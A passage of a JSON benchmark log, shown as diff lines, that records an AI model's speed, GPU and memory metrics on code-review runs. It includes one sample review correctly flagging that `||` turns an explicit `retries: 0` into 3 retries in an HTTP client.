+   "prompt_tokens": 1976,
+   "completion_tokens": 1689,
+   "prefill_tok_s": 11995.2,
+   "decode_tok_s": 112.9,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/http/client.ts\n      issue_header: |\n        Possible Bug\n      issue_content: |\n        Switching the default from `??` to `||` makes an explicit `retries: 0` fall back to 3, which directly contradicts the new doc comment stating that 0 disables retries and is required for non-idempotent calls. Any caller that passes `retries: 0` for a POST/PUT/PATCH will silently retry up to 3 times on a non-ok response, risking duplicated side effects.\n      start_line: 8\n      end_line: 8\n      existing_code: |\n        const retries = options.retries || 3\n      improved_code: |\n        const retries = options.retries ?? 3\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 5590
+  }
+ },
+ "machine_before": {
+  "loadavg": [
+   "5.34",
+   "5.43",
+   "6.23"
+  ],
+  "mem_available_gb": 42.3,
+  "swap_used_gb": 15.6
+ },
+ "first_request_seconds": 0.34,
+ "speed": {
+  "seconds": 10.27,
+  "first_token_seconds": 5.92,
+  "prompt_tokens": 21049,
+  "completion_tokens": 473,
+  "prefill_tok_s": 3557.9,
+  "decode_tok_s": 108.7,
+  "finish": "stop",
+  "reasoning_chars": 453
+ },
+ "gpu_reviews": {
+  "seconds": 182.5,
+  "peak_vram_mib": 21333.0,
+  "avg_power_w": 145.0,
+  "max_power_w": 146.166,
+  "energy_j": 26119,
+  "avg_gpu_util": 95.1,
+  "max_temp_c": 82.0,
+  "power_capped_s": 1.9
+ },
+ "two_parallel": {
+  "wall_seconds": 34.1,
+  "tok_s_total": 113.9
+ },
+ "gpu_run": {
+  "seconds": 230.3,
+  "peak_vram_mib": 21333.0,
+  "avg_power_w": 143.0,
+  "max_power_w": 146.166,
+  "energy_j": 32671,
+  "avg_gpu_util": 93.8,
+  "max_temp_c": 82.0,
+  "power_capped_s": 6.5
+ },
+ "machine_after": {
+  "loadavg": [
+   "6.17",
+   "5.66",
+   "6.12"
+  ],
+  "mem_available_gb": 39.9,
+  "swap_used_gb": 15.6
+ },
+ "median_review_seconds": 9.315000000000001
+}
